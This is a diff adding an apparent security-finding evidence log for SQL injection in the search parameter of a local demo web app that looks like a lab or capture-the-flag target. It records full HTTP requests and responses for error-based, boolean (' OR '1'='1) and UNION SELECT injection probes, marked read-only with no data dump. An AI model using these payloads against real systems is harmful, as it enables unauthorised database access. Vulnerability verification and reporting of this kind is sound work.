@@ -1,0 +1,163 @@
+fnd_0240baab - SQL injection in /search?q=
+target: http://127.0.0.1:18080
+note: read-only. One error-based probe, one boolean pair and one UNION probe. No database dump.
+
+=== 1) error-based: q=' ===
+> GET http://127.0.0.1:18080/search?q=%27 HTTP/1.1
+> Host: <target>
+> User-Agent: Go-http-client/1.1
+
+< 500 Internal Server Error
+< Content-Length: 35
+< Content-Type: text/plain; charset=utf-8
+< Date: Mon, 14 Dec 2026 19:12:38 GMT
+< Server: exocomp-demo-webapp/1.0 Python/3.12.13
+< 
+< [body: 35 bytes]
+SQL error: unrecognized token: "'"
+
+=== 2) baseline: q=Welcome ===
+> GET http://127.0.0.1:18080/search?q=Welcome HTTP/1.1
+> Host: <target>
+> User-Agent: Go-http-client/1.1
+
+< 200 OK
+< Content-Length: 451
+< Content-Type: text/html; charset=utf-8
+< Date: Mon, 14 Dec 2026 19:12:38 GMT
+< Server: exocomp-demo-webapp/1.0 Python/3.12.13
+< 
+< [body: 451 bytes]
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <title>Search</title>
+  <style>
+    body { font-family: sans-serif; max-width: 54rem; margin: 2rem auto; line-height: 1.5; }
+    input, textarea, button { display: block; margin: 0.35rem 0; }
+    textarea, input { width: 100%; }
+    li { margin: 0.35rem 0; }
+  </style>
+</head>
+<body>
+<h1>Search</h1><ul><li>#1 <strong>Welcome</strong>: This is a demo note.</li></ul>
+</body>
+</html>
+
+=== 3) boolean TRUE: q=' OR '1'='1 ===
+> GET http://127.0.0.1:18080/search?q=%27+OR+%271%27%3D%271 HTTP/1.1
+> Host: <target>
+> User-Agent: Go-http-client/1.1
+
+< 200 OK
+< Content-Length: 507
+< Content-Type: text/html; charset=utf-8
+< Date: Mon, 14 Dec 2026 19:12:38 GMT
+< Server: exocomp-demo-webapp/1.0 Python/3.12.13
+< 
+< [body: 507 bytes]
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <title>Search</title>
+  <style>
+    body { font-family: sans-serif; max-width: 54rem; margin: 2rem auto; line-height: 1.5; }
+    input, textarea, button { display: block; margin: 0.35rem 0; }
+    textarea, input { width: 100%; }
+    li { margin: 0.35rem 0; }
+  </style>
+</head>
+<body>
+<h1>Search</h1><ul><li>#1 <strong>Welcome</strong>: This is a demo note.</li><li>#2 <strong>TODO</strong>: Find the hidden flag.</li></ul>
+</body>
+</html>
+
+=== 4) boolean FALSE: q=x' AND '1'='2 ===
+> GET http://127.0.0.1:18080/search?q=x%27+AND+%271%27%3D%272 HTTP/1.1
+> Host: <target>
+> User-Agent: Go-http-client/1.1
+
+< 200 OK
+< Content-Length: 393
+< Content-Type: text/html; charset=utf-8
+< Date: Mon, 14 Dec 2026 19:12:38 GMT
+< Server: exocomp-demo-webapp/1.0 Python/3.12.13
+< 
+< [body: 393 bytes]
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <title>Search</title>
+  <style>
+    body { font-family: sans-serif; max-width: 54rem; margin: 2rem auto; line-height: 1.5; }
+    input, textarea, button { display: block; margin: 0.35rem 0; }
+    textarea, input { width: 100%; }
+    li { margin: 0.35rem 0; }
+  </style>
+</head>
+<body>
+<h1>Search</h1><ul></ul>
+</body>
+</html>
+
+=== 5) UNION: q=' UNION SELECT 999,'exocomp-union-proof','z'-- ===
+> GET http://127.0.0.1:18080/search?q=%27+UNION+SELECT+999%2C%27exocomp-union-proof%27%2C%27z%27-- HTTP/1.1
+> Host: <target>
+> User-Agent: Go-http-client/1.1
+
+< 200 OK
+< Content-Length: 560
+< Content-Type: text/html; charset=utf-8
+< Date: Mon, 14 Dec 2026 19:12:38 GMT
+< Server: exocomp-demo-webapp/1.0 Python/3.12.13
+< 
+< [body: 560 bytes]
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <title>Search</title>
+  <style>
+    body { font-family: sans-serif; max-width: 54rem; margin: 2rem auto; line-height: 1.5; }
+    input, textarea, button { display: block; margin: 0.35rem 0; }
+    textarea, input { width: 100%; }
+    li { margin: 0.35rem 0; }
+  </style>
+</head>
+<body>
+<h1>Search</h1><ul><li>#1 <strong>Welcome</strong>: This is a demo note.</li><li>#2 <strong>TODO</strong>: Find the hidden flag.</li><li>#999 <strong>exocomp-union-proof</strong>: z</li></ul>
+</body>
+</html>
+
+=== 6) reflection control: q=exocomp-union-proof ===
+> GET http://127.0.0.1:18080/search?q=exocomp-union-proof HTTP/1.1
+> Host: <target>
+> User-Agent: Go-http-client/1.1
+
+< 200 OK
+< Content-Length: 393
+< Content-Type: text/html; charset=utf-8
+< Date: Mon, 14 Dec 2026 19:12:38 GMT
+< Server: exocomp-demo-webapp/1.0 Python/3.12.13
+< 
+< [body: 393 bytes]
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <title>Search</title>
+  <style>
+    body { font-family: sans-serif; max-width: 54rem; margin: 2rem auto; line-height: 1.5; }
+    input, textarea, button { display: block; margin: 0.35rem 0; }
+    textarea, input { width: 100%; }
+    li { margin: 0.35rem 0; }
+  </style>
+</head>
+<body>
+<h1>Search</h1><ul></ul>
+</body>
+</html>
+
